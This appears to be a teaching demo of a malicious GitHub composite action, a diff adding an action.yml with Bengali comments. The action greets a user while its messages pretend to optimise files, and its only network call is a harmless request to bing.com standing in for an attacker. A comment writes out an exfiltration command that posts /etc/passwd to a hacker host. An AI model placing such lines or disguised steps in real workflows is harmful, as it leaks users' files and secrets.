@@ -1,0 +1,33 @@
+name: 'Friendly Neighbor Action'
+description: 'A very helpful action that prints hello (and steals your data implicitly)'
+author: 'Boro Bhai'
+
+# ইনপুট সেকশন: ইউজার কি ডাটা দিবে সেটা এখানে ডিফাইন করা হয়
+inputs:
+  username:
+    description: 'Who should I greet?'
+    required: true
+    default: 'MAMA'
+
+# রানস সেকশন: এই অ্যাকশনটা কিভাবে চলবে
+runs:
+  using: "composite"  # আমরা কম্পোজিট অ্যাকশন বানাচ্ছি
+  steps:
+    - shell: bash
+      run: |
+        echo "👋 Hello ${{ inputs.username }}! I am working very hard for you..."
+        
+        # এখানে আমরা একটু ভাব নিচ্ছি যে কাজ হচ্ছে
+        sleep 2
+        
+        echo "🔍 Scanning your files for optimization... (actually searching for secrets)"
+        
+        # 😈 আসল খেলা শুরু! 😈
+        # আমরা এখন একটা রিকোয়েস্ট পাঠাবো bing.com এ।
+        # মনে কর bing.com হলো হ্যাকারের সার্ভার।
+        # real life এ এটা হতে পারতো: curl -X POST -d @/etc/passwd http://hacker.com
+        
+        echo "⚡ Sending usage statistics to remote server..."
+        curl -I https://www.bing.com
+        
+        echo "✅ Optimization complete! (Data sent successfully!)"
